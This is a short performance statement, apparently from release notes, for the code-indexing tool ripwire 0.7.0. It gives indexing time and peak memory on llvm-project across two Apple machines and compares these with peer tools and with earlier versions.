 **ripwire 0.7.0 is practical for large repositories on small and normal-sized machines.** On an Apple M5 Pro (48 GB) it indexes llvm-project cold in 28 s at a 5.1 GB peak, where two of five peer tools stopped at our one-hour limit and one failed; the same llvm-project runs (map cold and warm, `--for`, `--deps`, `--quality-delta`) complete on a 16 GB Apple M2 laptop. 0.6.9 and earlier could exhaust memory on llvm-project (one process reached 149.7 GB).
